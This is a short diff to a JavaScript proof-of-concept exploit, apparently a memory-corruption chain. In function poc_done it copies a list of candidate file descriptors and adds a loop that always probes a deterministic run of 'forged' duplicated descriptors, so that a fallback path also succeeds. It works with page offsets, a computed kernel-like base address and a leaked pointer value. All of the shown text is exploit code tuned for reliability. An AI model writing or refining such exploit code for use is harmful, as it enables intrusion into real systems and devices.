@@ -1293,7 +1293,13 @@ function poc_done() {
       const tail = tails[0];
       q.p24FromC2 = useC2;
       const p24pg = tail.pg;
-      q.p24pg = p24pg; q.tbBpg = tb.pg; q.tbOff = tb.s; q.tbFp = tb.fp; q.tbCount = tb.count; q.candFds = tb.cands;
+      q.p24pg = p24pg; q.tbBpg = tb.pg; q.tbOff = tb.s; q.tbFp = tb.fp; q.tbCount = tb.count; q.candFds = tb.cands.slice();
+      // probe750 FIX1: forged dup run is deterministic [firstDup, firstDup+RUNLEN). Always probe it
+      // so the fallback path (tbOff=0x8) hits too. fgetfl is read-only; the R===16 slotWant+bounds
+      // check rejects any non-forged fd, so extra candidates never cause a false positive.
+      for (let fd = q.firstDup; fd < q.firstDup + P749_RUNLEN && fd <= q.lastDup; fd++) {
+        if (q.candFds.indexOf(fd) < 0) q.candFds.push(fd);
+      }
       const kBase = tail.big;
       const k24 = BigInt.asUintN(64, kBase + 24n * 0x4000n);
       const realFp = p749U64(c2.b, tb.pg * P749_SZ + tb.s);
